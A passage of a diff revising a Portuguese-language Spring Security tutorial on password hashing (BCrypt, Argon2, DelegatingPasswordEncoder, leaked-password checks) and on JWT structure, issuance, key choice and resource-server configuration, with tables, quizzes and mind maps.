 custo 14 →  980 ms
 ```
 
-Escolha o maior custo cujo tempo ainda seja aceitável no seu endpoint de login, lembrando que ele será pago em **toda** autenticação.
+Cada +1 **dobra** o tempo. Escolha o maior custo que ainda deixe o login confortável, e revise o valor de tempos em tempos.
 
-#### `DelegatingPasswordEncoder` e migração transparente
+### Migrando de algoritmo sem invalidar senhas
 
-```java
+```java title="src/main/java/br/com/loja/config/SegurancaConfig.java"
 @Bean
 PasswordEncoder passwordEncoder() {
-    String padrao = "bcrypt";
     Map<String, PasswordEncoder> encoders = new HashMap<>();
     encoders.put("bcrypt", new BCryptPasswordEncoder(12));
     encoders.put("argon2", Argon2PasswordEncoder.defaultsForSpringSecurity_v5_8());
-    encoders.put("pbkdf2", Pbkdf2PasswordEncoder.defaultsForSpringSecurity_v5_8());
-    encoders.put("noop",   NoOpPasswordEncoder.getInstance());     // só para ler hashes legados!
 
-    var delegating = new DelegatingPasswordEncoder(padrao, encoders);
-    delegating.setDefaultPasswordEncoderForMatches(encoders.get("noop"));  // hashes antigos sem prefixo
+    var delegating = new DelegatingPasswordEncoder("bcrypt", encoders);
     return delegating;
 }
 ```
 
-```text
+```text title="como os hashes ficam"
 {bcrypt}$2a$12$…
 {argon2@SpringSecurity_v5_8}$argon2id$v=19$m=16384,t=2,p=1$…
 ```
 
-```java
-// re-hash automático no login
+Cada hash carrega o nome do algoritmo. Trocar o padrão não invalida as senhas antigas.
+
+```java title="src/main/java/br/com/loja/usuario/ReHashService.java"
 @Service
 class ReHashService implements UserDetailsPasswordService {
 
     private final UsuarioRepository repo;
-    private final PasswordEncoder encoder;
 
     @Override
     @Transactional
     public UserDetails updatePassword(UserDetails user, String novoHash) {
         repo.findByEmailIgnoreCase(user.getUsername())
-            .ifPresent(u -> u.definirSenha(novoHash));     // o Spring chama isso quando detecta hash antigo
+            .ifPresent(u -> u.definirSenha(novoHash));      // o Spring chama isto no login
         return user;
     }
 }
 ```
 
-#### Argon2id (recomendação atual da OWASP)
+| Algoritmo | Observação |
+| --- | --- |
+| **BCrypt** | Maduro, simples, suportado em tudo. Escolha segura |
+| **Argon2id** | Vencedor da *Password Hashing Competition*; resiste a GPU por usar memória |
+| **scrypt** | Também usa memória; menos comum |
+| **PBKDF2** | Exigido por alguns padrões (FIPS); precisa de muitas iterações |
 
-```xml
-<dependency>
-    <groupId>org.bouncycastle</groupId>
-    <artifactId>bcprov-jdk18on</artifactId>
-</dependency>
+### Política de senha moderna
+
+```java title="src/main/java/br/com/loja/auth/CadastroRequest.java"
+@NotBlank
+@Size(min = 12, max = 64, message = "use de 12 a 64 caracteres (frases longas são ótimas)")
+String senha
 ```
 
-```java
-@Bean
-PasswordEncoder argon2() {
-    // (saltLength, hashLength, paralelismo, memóriaEmKB, iterações) — confira os parâmetros recomendados
-    return new Argon2PasswordEncoder(16, 32, 1, 1 << 14, 2);
-}
-```
-
-#### Bloqueando senhas comuns e vazadas
-
-```java
-@Component
-class VerificadorDeSenhaFraca {
-
-    private static final Set<String> PIORES = Set.of(
-        "123456789", "senha123456", "password123", "qwertyuiop", "11111111");
-
-    void validar(String senha, String email) {
-        String s = senha.toLowerCase();
-        if (PIORES.contains(s)) throw new SenhaFraca("Esta senha é muito comum");
-        if (s.contains(email.split("@")[0].toLowerCase())) throw new SenhaFraca("A senha não pode conter seu e-mail");
-        if (s.chars().distinct().count() < 5) throw new SenhaFraca("A senha é muito repetitiva");
-    }
-}
-```
-
-Consulta a vazamentos com **k-anonymity** (só os 5 primeiros caracteres do hash saem da sua máquina):
-
-```java
-@Service
-class VazamentoService {
-
-    private final RestClient client;   // https://api.pwnedpasswords.com
-
-    boolean jaVazou(String senha) {
-        String sha1 = HexFormat.of().formatHex(
-            MessageDigest.getInstance("SHA-1").digest(senha.getBytes(StandardCharsets.UTF_8))).toUpperCase();
-        String prefixo = sha1.substring(0, 5), sufixo = sha1.substring(5);
-
-        String corpo = client.get().uri("/range/{p}", prefixo).retrieve().body(String.class);
-        return corpo.lines().anyMatch(l -> l.startsWith(sufixo));     // a senha NUNCA é enviada
-    }
-}
-```
-
-#### Validação de política no cadastro
-
-```java
-public record CadastroRequest(
-    @NotBlank @Email String email,
-    @NotBlank
-    @Size(min = 12, max = 64, message = "use de 12 a 64 caracteres (frases longas são ótimas)")
-    String senha) {}
-```
-
-```text
-Diretrizes modernas (NIST):
+```text title="diretrizes atuais (NIST)"
 ✓ tamanho mínimo generoso (12+) e máximo alto (64+)
 ✓ permitir espaços, símbolos e colar do gerenciador de senhas
 ✓ bloquear senhas comuns e vazadas
 ✗ NÃO exigir troca periódica sem motivo
 ✗ NÃO exigir composição artificial ("1 maiúscula, 1 símbolo…")
-✗ NÃO usar perguntas secretas ("nome do seu cachorro")
+✗ NÃO usar perguntas secretas
 ```
 
-#### Nunca registre a senha
+### Verificando senhas vazadas sem enviá-las
 
-```java
-// RUIM
-log.info("login recebido: {}", request);               // o toString do record imprime a senha
+```java title="src/main/java/br/com/loja/auth/VazamentoService.java"
+@Service
+public class VazamentoService {
 
-// BOM: record com toString próprio (como no tópico 2) e log do que importa
-log.info("login recebido email={}", mascarar(request.email()));
+    private final RestClient client;        // https://api.pwnedpasswords.com
+
+    public boolean jaVazou(String senha) throws NoSuchAlgorithmException {
+        String sha1 = HexFormat.of().formatHex(
+            MessageDigest.getInstance("SHA-1").digest(senha.getBytes(StandardCharsets.UTF_8)))
+            .toUpperCase();
+
+        String prefixo = sha1.substring(0, 5);      // ① só 5 caracteres saem da sua máquina
+        String sufixo  = sha1.substring(5);
+
+        String corpo = client.get().uri("/range/{p}", prefixo).retrieve().body(String.class);
+        return corpo != null && corpo.lines().anyMatch(l -> l.startsWith(sufixo));
+    }
+}
 ```
 
-```xml
-<!-- logback: rede de segurança que apaga padrões sensíveis -->
-<configuration>
-  <conversionRule conversionWord="mask" class="br.com.loja.log.MascaraConverter"/>
-  <appender name="CONSOLE" class="ch.qos.logback.core.ConsoleAppender">
-    <encoder><pattern>%d %-5level %mask%n</pattern></encoder>
-  </appender>
-</configuration>
+É o modelo *k-anonymity*: o serviço devolve todos os hashes com aquele prefixo, e a comparação acontece localmente. A senha nunca é enviada.
+
+:::mapa Mapa mental
+Hash lento, com salt e custo ajustável: BCrypt ou Argon2id.
+`encode` para gravar, `matches` para conferir — nunca `equals`.
+Custo medido na sua máquina, mirando 100 a 500 ms.
+`DelegatingPasswordEncoder` permite trocar de algoritmo sem invalidar nada.
+Tamanho mínimo e lista de vazadas valem mais que regras de composição.
+:::
+
+```quiz
+P: Por que SHA-256 não serve para guardar senhas?
++ Porque é rápido demais: uma GPU testa bilhões de combinações por segundo
+- Porque é reversível
+- Porque não aceita salt
+- Porque foi quebrado criptograficamente
+> Ele é excelente para integridade, que é exatamente o caso em que a velocidade ajuda.
+
+P: Dois hashes BCrypt da mesma senha são diferentes. Como a verificação funciona?
++ O salt está dentro do hash, então `matches` o extrai e recalcula com ele
+- O Spring guarda o salt em outra coluna
+- O hash é normalizado antes da comparação
+- `matches` compara apenas os primeiros caracteres
+> É por isso que basta uma coluna no banco e que `equals` nunca funciona.
+
+P: Qual é o efeito de aumentar o custo do BCrypt de 10 para 12?
++ O tempo de cálculo fica cerca de quatro vezes maior
+- Dobra o tamanho do hash
+- Aumenta o tamanho do salt
+- Nenhum efeito prático
+> Cada incremento dobra as rodadas, então +2 é quatro vezes mais caro — para você e para o atacante.
+
+P: Para que serve `DelegatingPasswordEncoder`?
++ Permitir trocar de algoritmo no futuro, já que cada hash guarda o nome do algoritmo que o gerou
+- Suportar várias senhas por usuário
+- Acelerar a verificação
+- Criptografar o hash
+> Combinado com `UserDetailsPasswordService`, ele ainda re-hasheia a senha no próximo login.
 ```
 
 ---
 
-### Erros comuns
+## 5. JWT: anatomia e emissão
 
-- Usar `MessageDigest` com SHA-256 "porque é seguro" (é seguro para integridade, **não** para senhas).
-- Comparar hashes com `equals`/`==`.
-- Custo baixo demais por conveniência em produção (ou o mesmo custo baixo dos testes).
-- Não limitar o tamanho da senha (ataque de CPU com senhas gigantes e truncamento do BCrypt).
-- Enviar a senha por e-mail, ou "recuperar" a senha (se dá para recuperar, estava mal guardada). O correto é **redefinir** (projeto integrador).
+O JWT é o formato de token mais usado em APIs. Antes de usá-lo, é preciso saber exatamente o que ele é — e o que ele **não** é.
 
-### Exercícios
+### As três partes
 
-1. Gere três hashes da **mesma** senha e mostre que são diferentes, mas todos passam em `matches`.
-2. Meça o tempo do BCrypt para custos 8, 10, 12 e 14 e escolha um valor justificando.
-3. Migre usuários de um hash fraco para BCrypt usando `DelegatingPasswordEncoder` e `upgradeEncoding`.
-4. Implemente a validação de tamanho mínimo e máximo no cadastro e teste com 200 caracteres.
-
----
-## 4. JWT: tokens sem sessão no servidor
-
-O **JWT** (*JSON Web Token*, RFC 7519) é o formato de token mais usado em APIs. Antes de usá-lo, entenda o que ele **é** e o que **não é**.
-
-### O que é
-
-Um JWT é uma string com **três partes** separadas por ponto, cada uma em Base64URL:
-
-```text
-eyJhbGciOiJIUzI1NiJ9 . eyJzdWIiOiIxMiIsInJvbGVzIjpbIkFETUlOIl0sImV4cCI6MTc5ODAwMDAwMH0 . 3k9...
-└──── header ───────┘   └─────────────────────── payload (claims) ──────────────────────┘   └ assinatura ┘
+```text title="um JWT"
+eyJhbGciOiJIUzI1NiJ9 . eyJzdWIiOiIxMiIsInJvbGVzIjpbIkFETUlOIl19 . 3k9fQ2…
+└──── header ───────┘   └──────────── payload (claims) ────────┘   └ assinatura ┘
 ```
 
-```json
-// header
+```json title="header"
 { "alg": "HS256", "typ": "JWT" }
+```
 
-// payload (claims)
-{ "sub": "12", "iss": "https://api.minhaempresa.com", "aud": "app-web",
-  "roles": ["ADMIN"], "iat": 1797990000, "exp": 1797990900 }
+```json title="payload"
+{
+  "iss": "https://api.loja.com",
+  "sub": "12",
+  "aud": "app-web",
+  "iat": 1797990000,
+  "exp": 1797990900,
+  "jti": "a3f1c2e4-…",
+  "email": "ana@x.com",
+  "roles": ["USER"]
+}
 ```
 
 | Claim | Significado |
 | --- | --- |
-| `sub` | *Subject*: de quem é o token (id do usuário) |
-| `iss` | *Issuer*: quem emitiu |
-| `aud` | *Audience*: para quem o token é destinado |
-| `exp` | Expiração (segundos desde 1970) |
-| `iat` / `nbf` | Emitido em / não válido antes de |
-| `jti` | Identificador único do token (útil para revogação) |
+| `sub` | De quem é o token (id do usuário) |
+| `iss` | Quem emitiu |
+| `aud` | Para quem o token se destina |
+| `exp` | Expiração |
+| `iat` / `nbf` | Emitido em / válido a partir de |
+| `jti` | Identificador único do token |
 
-### O que o JWT NÃO é
+:::erro JWT assinado **não** é criptografado
+Qualquer pessoa decodifica o payload: é apenas Base64. A assinatura garante **integridade** e **autoria**, não sigilo. Nunca coloque senha, CPF, cartão ou qualquer dado sensível ali.
+:::
 
-> **JWT assinado não é criptografado.** Qualquer um decodifica o payload (Base64). A assinatura garante **integridade** (ninguém alterou) e **autoria** (foi emitido por quem tem a chave), **não sigilo**.
+```bash title="terminal — prove você mesmo"
+echo "$TOKEN" | cut -d. -f2 | base64 -d 2>/dev/null; echo
+```
 
-Portanto: **nunca coloque** senha, CPF, cartão ou qualquer dado sensível no payload. Para sigilo existe o JWE, raramente necessário.
-
-### Assinatura: simétrica ou assimétrica
+### Simétrica ou assimétrica?
 
 | | HS256 (simétrica) | RS256 / ES256 (assimétrica) |
 | --- | --- | --- |
 | Chave | **Um segredo** compartilhado | **Par**: privada assina, pública verifica |
-| Quem verifica precisa de | O **mesmo segredo** (que também permite *emitir*) | Só a chave **pública** |
-| Bom para | Sistema único que emite e valida | **Vários serviços** validando tokens de um emissor (microsserviços) |
-| Risco | Vazou o segredo em qualquer serviço = todos comprometidos | Chave privada fica só no emissor |
+| Quem valida precisa de | O mesmo segredo (que também **emite**) | Só a chave pública |
+| Boa para | Sistema único que emite e valida | **Vários serviços** validando tokens de um emissor |
+| Risco | Vazou em um serviço, todos comprometidos | Chave privada fica só no emissor |
 
-Em arquiteturas com vários serviços, prefira **assimétrica**: os serviços só recebem a chave pública (ou a obtêm por um endpoint **JWKS**).
+### Configuração (HS256, didática)
 
-### Access token e refresh token
-
-Tokens de acesso devem ser **curtos** (5 a 15 minutos), porque o JWT **não pode ser revogado facilmente** antes de expirar. Para não obrigar login a cada 15 minutos, usa-se um **refresh token**:
-
-| | Access token | Refresh token |
-| --- | --- | --- |
-| Vida | Curta (minutos) | Longa (dias) |
-| Enviado para | **Toda** requisição à API | **Só** o endpoint de renovação |
-| Formato | JWT (validado sem consultar o banco) | Geralmente **opaco** (string aleatória), guardado no banco |
-| Revogação | Difícil (espere expirar) | **Fácil** (apague do banco) |
-
-```text
-Login ───────────────► { access (15 min), refresh (7 dias) }
-Requisições ─────────► Authorization: Bearer <access>
-access expira (401) ─► POST /api/auth/refresh { refresh } ─► novo access (+ novo refresh)
+```yaml title="src/main/resources/application.yml"
+app:
+  jwt:
+    secret: ${JWT_SECRET}            # ≥ 32 bytes, sempre de variável de ambiente
+    issuer: https://api.loja.com
+    audience: app-web
+    access-ttl: PT15M
+    refresh-ttl: P7D
 ```
 
-**Rotação de refresh token:** a cada uso, emita um refresh **novo** e invalide o antigo. Se um refresh **já usado** reaparecer, é sinal de roubo: invalide a **família inteira** de tokens daquele usuário.
-
-### Gerando e validando JWT com o Spring (Nimbus)
-
-O Spring Security usa a biblioteca **Nimbus JOSE + JWT**. Para HS256 (didático):
-
-```java
+```java title="src/main/java/br/com/loja/config/JwtConfig.java"
 @Configuration
 class JwtConfig {
 
-    @Value("${app.jwt.secret}") private String segredo;      // ≥ 32 bytes, vindo de ENV
+    @Bean
+    SecretKey chaveJwt(@Value("${app.jwt.secret}") String segredo) {
+        byte[] bytes = segredo.getBytes(StandardCharsets.UTF_8);
+        if (bytes.length < 32) throw new IllegalStateException("JWT_SECRET precisa de 32+ bytes");
+        return new SecretKeySpec(bytes, "HmacSHA256");
+    }
 
     @Bean
-    JwtEncoder jwtEncoder() {
-        SecretKey key = new SecretKeySpec(segredo.getBytes(StandardCharsets.UTF_8), "HmacSHA256");
-        return new NimbusJwtEncoder(new ImmutableSecret<>(key));
-    }
-
-    @Bean
-    JwtDecoder jwtDecoder() {
-        SecretKey key = new SecretKeySpec(segredo.getBytes(StandardCharsets.UTF_8), "HmacSHA256");
-        return NimbusJwtDecoder.withSecretKey(key).macAlgorithm(MacAlgorithm.HS256).build();
+    JwtEncoder jwtEncoder(SecretKey chaveJwt) {
+        return new NimbusJwtEncoder(new ImmutableSecret<>(chaveJwt));
     }
 }
 ```
 
-Para RS256 em produção, gere um par de chaves, guarde a privada em um cofre (Vault, AWS Secrets Manager) e use `NimbusJwtDecoder.withPublicKey(...)` nos serviços que apenas validam.
+### Emitindo
 
-```bash
-# gerar par RSA para estudo
-openssl genpkey -algorithm RSA -out private.pem -pkeyopt rsa_keygen_bits:2048
-openssl rsa -pubout -in private.pem -out public.pem
-```
-
-Serviço que emite o token:
-
-```java
+```java title="src/main/java/br/com/loja/auth/TokenService.java"
 @Service
-class TokenService {
+public class TokenService {
 
     private final JwtEncoder encoder;
-    private final Duration validade;
-    private final String emissor;
-
-    TokenService(JwtEncoder encoder,
-                 @Value("${app.jwt.access-ttl:PT15M}") Duration validade,
-                 @Value("${app.jwt.issuer}") String emissor) {
-        this.encoder = encoder;
-        this.validade = validade;
-        this.emissor = emissor;
-    }
-
-    TokenResponse emitir(Authentication auth) {
-        Instant agora = Instant.now();
-        List<String> papeis = auth.getAuthorities().stream()
-            .map(GrantedAuthority::getAuthority)
-            .map(a -> a.startsWith("ROLE_") ? a.substring(5) : a)
-            .toList();
-
-        JwtClaimsSet claims = JwtClaimsSet.builder()
-            .issuer(emissor)
-            .issuedAt(agora)
-            .expiresAt(agora.plus(validade))
-            .subject(auth.getName())
-            .id(UUID.randomUUID().toString())
-            .claim("roles", papeis)
-            .build();
-
-        JwsHeader header = JwsHeader.with(MacAlgorithm.HS256).build();
-        String jwt = encoder.encode(JwtEncoderParameters.from(header, claims)).getTokenValue();
-        return new TokenResponse(jwt, "Bearer", validade.toSeconds());
-    }
-}
-```
-
-### Protegendo a API como *Resource Server*
-
-Com `spring-boot-starter-oauth2-resource-server` e um `JwtDecoder`, a API passa a aceitar `Authorization: Bearer <jwt>`:
-
-```java
-@Bean
-SecurityFilterChain api(HttpSecurity http) throws Exception {
-    http
-        .csrf(csrf -> csrf.disable())                       // API stateless, sem cookies
-        .sessionManagement(s -> s.sessionCreationPolicy(SessionCreationPolicy.STATELESS))
-        .authorizeHttpRequests(a -> a
-            .requestMatchers("/api/auth/login", "/api/auth/cadastro", "/api/auth/refresh").permitAll()
-            .requestMatchers("/api/admin/**").hasRole("ADMIN")
-            .anyRequest().authenticated())
-        .oauth2ResourceServer(o -> o.jwt(j -> j.jwtAuthenticationConverter(conversor())));
-    return http.build();
-}
-
-@Bean
-JwtAuthenticationConverter conversor() {
-    var authorities = new JwtGrantedAuthoritiesConverter();
-    authorities.setAuthoritiesClaimName("roles");       // nosso claim
-    authorities.setAuthorityPrefix("ROLE_");            // vira ROLE_ADMIN
-    var conversor = new JwtAuthenticationConverter();
-    conversor.setJwtGrantedAuthoritiesConverter(authorities);
-    return conversor;
-}
-```
-
-Por padrão o conversor lê o claim `scope`/`scp` com prefixo `SCOPE_`. Como usamos `roles`, ajustamos o nome do claim e o prefixo.
-
-No controller, o token validado vira um `Jwt` injetável:
-
-```java
-@GetMapping("/api/eu")
-Map<String, Object> eu(@AuthenticationPrincipal Jwt jwt) {
-    return Map.of("id", jwt.getSubject(), "papeis", jwt.getClaimAsStringList("roles"));
-}
-```
-
-### Validações extras
-
-O `NimbusJwtDecoder` já confere assinatura e `exp`/`nbf`. Acrescente **emissor** e **audiência**:
-
-```java
-@Bean
-JwtDecoder jwtDecoder(@Value("${app.jwt.issuer}") String emissor) {
-    NimbusJwtDecoder decoder = NimbusJwtDecoder.withSecretKey(chave()).build();
-    OAuth2TokenValidator<Jwt> padrao = JwtValidators.createDefaultWithIssuer(emissor);
-    OAuth2TokenValidator<Jwt> audiencia = jwt ->
-        jwt.getAudience().contains("app-web")
-            ? OAuth2TokenValidatorResult.success()
-            : OAuth2TokenValidatorResult.failure(new OAuth2Error("invalid_token", "audiência inválida", null));
-    decoder.setJwtValidator(new DelegatingOAuth2TokenValidator<>(padrao, audiencia));
-    return decoder;
-}
-```
-
-### Onde guardar o token no cliente
-
-| Local | Prós | Contras |
-| --- | --- | --- |
-| `localStorage` | Simples | **Qualquer XSS rouba o token** |
-| Cookie `HttpOnly` + `Secure` + `SameSite` | JavaScript não lê o cookie (resiste a XSS) | Reabre o risco de **CSRF** (tópico 9) |
-| Memória (variável) | Resiste a roubo persistente | Perde-se ao recarregar a página |
-
-Não existe opção perfeita. Um padrão comum: **access token em memória** + **refresh token em cookie `HttpOnly`/`SameSite`** só para o endpoint de renovação.
-
-### Revogação e logout
-
-Como o servidor não guarda sessão, "logout" de um JWT não o invalida. Estratégias:
-
-1. **TTL curto** + refresh token revogável (a mais usada).
-2. **Lista de bloqueio** (*denylist*) de `jti` no Redis, com TTL igual ao restante da vida do token.
-3. **Versão do token** no usuário: `tokenVersion` no banco e no claim; ao trocar a senha, incremente e rejeite tokens antigos.
-
-### Ataques clássicos a JWT
-
-| Ataque | Descrição | Defesa |
-| --- | --- | --- |
-| `alg: none` | Atacante troca o algoritmo para "nenhum" e remove a assinatura | Bibliotecas modernas rejeitam; **fixe o algoritmo esperado** |
-| Confusão RS256↔HS256 | Usa a chave pública como segredo HMAC | Fixe o algoritmo no decoder |
-| Segredo fraco | HS256 com segredo curto é quebrado por força bruta | Segredo aleatório de **≥ 256 bits** |
-| Token sem `exp` | Vale para sempre | Exija e valide `exp` |
-| Dados sensíveis no payload | Qualquer um lê | Payload só com o mínimo |
-| Roubo via XSS | Token em `localStorage` | `HttpOnly`, CSP, sanitização |
-
-### Mais exemplos na prática
-
-#### Decodificando um JWT na mão (prova de que não é segredo)
-
-```bash
-TOKEN="eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMiIsInJvbGVzIjpbIkFETUlOIl19.abc"
-
-echo $TOKEN | cut -d. -f1 | base64 -d 2>/dev/null; echo    # {"alg":"HS256"}
-echo $TOKEN | cut -d. -f2 | base64 -d 2>/dev/null; echo    # {"sub":"12","roles":["ADMIN"]}
-```
-
-Qualquer pessoa com o token lê o payload. A assinatura impede **alterar**, não **ler**.
-
-#### Serviço de tokens completo (access + refresh com rotação)
-
-```java
-@Service
-class TokenService {
-
-    private final JwtEncoder encoder;
-    private final RefreshTokenRepository refreshRepo;
     private final JwtProperties props;
 
-    TokenRespostaDto emitirPar(UsuarioAutenticado usuario, UUID familia) {
+    public TokenService(JwtEncoder encoder, JwtProperties props) {
+        this.encoder = encoder;
+        this.props = props;
+    }
+
+    public String emitirAccessToken(UsuarioAutenticado u) {
         Instant agora = Instant.now();
+
+        List<String> papeis = u.getAuthorities().stream()
+            .map(GrantedAuthority::getAuthority)
+            .filter(a -> a.startsWith("ROLE_"))
+            .map(a -> a.substring(5))
+            .toList();
 
         JwtClaimsSet claims = JwtClaimsSet.builder()
             .issuer(props.issuer())
             .audience(List.of(props.audience()))
-            .subject(usuario.getId().toString())
+            .subject(u.getId().toString())                 // ① id, não e-mail: e-mail muda
             .issuedAt(agora)
-            .expiresAt(agora.plus(props.accessTtl()))
-            .id(UUID.randomUUID().toString())
-            .claim("email", usuario.getUsername())
-            .claim("roles", usuario.getAuthorities().stream()
-                .map(GrantedAuthority::getAuthority)
-                .filter(a -> a.startsWith("ROLE_")).map(a -> a.substring(5)).toList())
-            .claim("tv", usuario.getTokenVersion())            // versão: invalida tudo ao trocar a senha
+            .expiresAt(agora.plus(props.accessTtl()))      // ② curto: 15 minutos
+            .id(UUID.randomUUID().toString())              // ③ jti, para revogação (aula 7)
+            .claim("email", u.getUsername())
+            .claim("roles", papeis)
+            .claim("tv", u.getTokenVersion())              // ④ versão, para invalidação em massa
             .build();
 
-        String access = encoder.encode(JwtEncoderParameters.from(
-            JwsHeader.with(MacAlgorithm.HS256).build(), claims)).getTokenValue();
-
-        String refresh = gerarOpaco();
-        refreshRepo.save(new RefreshToken(
-            usuario.getId(), sha256(refresh),                  // guarda só o HASH
-            familia != null ? familia : UUID.randomUUID(),
-            agora.plus(props.refreshTtl())));
-
-        return new TokenRespostaDto(access, refresh, "Bearer", props.accessTtl().toSeconds());
-    }
-
-    private String gerarOpaco() {
-        byte[] b = new byte[32];
-        new SecureRandom().nextBytes(b);
-        return Base64.getUrlEncoder().withoutPadding().encodeToString(b);
-    }
-
-    private String sha256(String valor) {
-        try {
-            return HexFormat.of().formatHex(MessageDigest.getInstance("SHA-256")
-                .digest(valor.getBytes(StandardCharsets.UTF_8)));
-        } catch (NoSuchAlgorithmException e) { throw new IllegalStateException(e); }
+        JwsHeader header = JwsHeader.with(MacAlgorithm.HS256).build();
+        return encoder.encode(JwtEncoderParameters.from(header, claims)).getTokenValue();
     }
 }
 ```
 
-#### Renovação com detecção de reuso
-
-```java
-@Service
-class RefreshService {
-
-    @Transactional
-    public TokenRespostaDto renovar(String refreshBruto) {
-        String hash = sha256(refreshBruto);
-        RefreshToken token = repo.findByTokenHash(hash)
-            .orElseThrow(() -> new BadCredentialsException("Refresh token inválido"));
-
-        if (token.isUsado()) {
-            // alguém está reusando um token já rotacionado: provável roubo
-            repo.revogarFamilia(token.getFamilia());
-            log.warn("reuso de refresh token detectado usuario={} familia={}",
-                     token.getUsuarioId(), token.getFamilia());
-            throw new BadCredentialsException("Sessão encerrada por segurança");
-        }
-        if (token.getExpiraEm().isBefore(Instant.now())) {
-            throw new BadCredentialsException("Refresh token expirado");
-        }
-
-        token.marcarUsado();                                  // rotação
-        UsuarioAutenticado u = carregar(token.getUsuarioId());
-        return tokenService.emitirPar(u, token.getFamilia()); // mesma família
-    }
-}
+```anotacao
+20: o `sub` identifica o usuário de forma estável. E-mail pode ser alterado pelo próprio usuário.
+22: TTL curto é a principal defesa de um token que não pode ser revogado individualmente.
+23: o jti permite colocar um token específico em uma lista de bloqueio.
+26: `tv` comparado com o banco invalida todos os tokens de um usuário de uma vez.
 ```
 
-```java
-@PostMapping("/api/auth/logout")
-@ResponseStatus(HttpStatus.NO_CONTENT)
-void logout(@RequestBody RefreshRequest req) { refreshService.revogar(req.refreshToken()); }
-```
+### Chaves assimétricas, para vários serviços
 
-#### Chaves assimétricas (RS256) e JWKS
-
-```bash
+```bash title="terminal"
 openssl genpkey -algorithm RSA -out private.pem -pkeyopt rsa_keygen_bits:2048
 openssl rsa -pubout -in private.pem -out public.pem
 ```
 
-```java
+```java title="src/main/java/br/com/loja/config/JwtRsaConfig.java"
 @Configuration
 class JwtRsaConfig {
 
@@ -1515,38 +1144,149 @@ class JwtRsaConfig {
         return new ImmutableJWKSet<>(new JWKSet(chave));
     }
 
-    @Bean JwtEncoder jwtEncoder(JWKSource<SecurityContext> jwks) { return new NimbusJwtEncoder(jwks); }
-
-    @Bean JwtDecoder jwtDecoder(RSAPublicKey pub) {
-        return NimbusJwtDecoder.withPublicKey(pub).signatureAlgorithm(SignatureAlgorithm.RS256).build();
-    }
+    @Bean
+    JwtEncoder jwtEncoder(JWKSource<SecurityContext> jwks) { return new NimbusJwtEncoder(jwks); }
 }
 ```
 
-```yaml
-# os outros serviços só precisam disso: nenhuma chave privada sai do emissor
-spring.security.oauth2.resourceserver.jwt.jwk-set-uri: https://auth.loja.com/.well-known/jwks.json
+Os serviços que apenas validam recebem só a chave pública — ou a obtêm sozinhos por um endpoint JWKS (aula 6).
+
+### Ataques clássicos
+
+| Ataque | Descrição | Defesa |
+| --- | --- | --- |
+| `alg: none` | Troca o algoritmo para "nenhum" e remove a assinatura | Bibliotecas modernas rejeitam; **fixe o algoritmo esperado** |
+| Confusão RS256 ↔ HS256 | Usa a chave pública como segredo HMAC | Fixe o algoritmo no decoder |
+| Segredo fraco | HS256 com segredo curto é quebrado por força bruta | Segredo aleatório de **256 bits ou mais** |
+| Sem `exp` | Token vale para sempre | Exija e valide `exp` |
+| Dados sensíveis no payload | Qualquer um lê | Só o mínimo necessário |
+| Roubo via XSS | Token em `localStorage` | `HttpOnly`, CSP, sanitização |
+
+### Onde guardar no cliente
+
+| Local | Prós | Contras |
+| --- | --- | --- |
+| `localStorage` | Simples | **Qualquer XSS rouba o token** |
+| Cookie `HttpOnly`+`Secure`+`SameSite` | JavaScript não lê | Reabre o risco de CSRF (aula 14) |
+| Memória (variável) | Resiste a roubo persistente | Perde ao recarregar a página |
+
+:::dica O padrão mais comum
+*Access token* em **memória** e *refresh token* em cookie `HttpOnly` restrito à rota de renovação. Combina o melhor dos dois.
+:::
+
+:::mapa Mapa mental
+JWT = header + payload + assinatura, tudo legível, nada secreto.
+`sub` com id, `exp` curto, `jti` para revogar, `iss`/`aud` para validar.
+HS256 para um sistema; RS256 quando outros serviços validam.
+Segredo de 32+ bytes, sempre de variável de ambiente.
+:::
+
+```quiz
+P: Um colega quer colocar o CPF do usuário no payload do JWT para evitar uma consulta. O que responder?
++ Que o payload é legível por qualquer um, então dado pessoal ali é vazamento
+- Que funciona, desde que o token seja assinado
+- Que funciona, desde que o token seja curto
+- Que só é problema se o token for HS256
+> Assinatura garante que ninguém **altera** o conteúdo, não que ninguém o **lê**.
+
+P: Por que usar o id do usuário no `sub` em vez do e-mail?
++ Porque o e-mail pode ser alterado, e o `sub` precisa ser estável
+- Porque o e-mail deixa o token maior
+- Porque o padrão JWT proíbe texto no `sub`
+- Porque o id é criptografado
+> Tokens emitidos antes da troca de e-mail passariam a apontar para um identificador que não existe mais.
+
+P: Em uma arquitetura com cinco serviços validando tokens de um emissor central, qual algoritmo faz mais sentido?
+- HS256, com o segredo compartilhado entre os cinco
++ RS256, porque os serviços só precisam da chave pública
+- Nenhum: cada serviço deve emitir o próprio token
+- `alg: none`, com validação na borda
+> Com HS256, qualquer um dos cinco serviços poderia **emitir** tokens válidos.
+
+P: Qual é a principal defesa contra um token roubado, já que o JWT não pode ser revogado individualmente com facilidade?
++ Tempo de vida curto, combinado com refresh token revogável
+- Guardar o token em `localStorage`
+- Aumentar o tamanho do segredo
+- Usar `alg: none`
+> O custo de um token roubado passa a ser de minutos, e não de dias.
 ```
 
-#### Validadores extras: emissor, audiência e versão do token
+---
 
-```java
+## 6. Resource Server: validando o token em cada requisição
+
+Emitir é metade. Esta aula configura a API para aceitar `Authorization: Bearer`, converter claims em authorities e rejeitar o que não presta.
+
+### A configuração mínima
+
+```xml title="pom.xml"
+<dependency>
+    <groupId>org.springframework.boot</groupId>
+    <artifactId>spring-boot-starter-oauth2-resource-server</artifactId>
+</dependency>
+```
+
+```java title="src/main/java/br/com/loja/config/SecurityConfig.java"
 @Bean
-JwtDecoder jwtDecoder(JwtProperties props, UsuarioRepository repo) {
-    NimbusJwtDecoder decoder = NimbusJwtDecoder.withSecretKey(chave(props)).build();
+SecurityFilterChain api(HttpSecurity http, JwtAuthenticationConverter conversor) throws Exception {
+    return http
+        .securityMatcher("/api/**")
+        .csrf(AbstractHttpConfigurer::disable)
+        .sessionManagement(s -> s.sessionCreationPolicy(SessionCreationPolicy.STATELESS))
+        .authorizeHttpRequests(a -> a
+            .requestMatchers("/api/auth/**").permitAll()
+            .requestMatchers("/api/admin/**").hasRole("ADMIN")
+            .anyRequest().authenticated())
+        .oauth2ResourceServer(o -> o.jwt(j -> j.jwtAuthenticationConverter(conversor)))
+        .build();
+}
+```
+
+### Convertendo claims em authorities
+
+```java title="src/main/java/br/com/loja/config/JwtConversorConfig.java"
+@Bean
+JwtAuthenticationConverter jwtAuthenticationConverter() {
+    var authorities = new JwtGrantedAuthoritiesConverter();
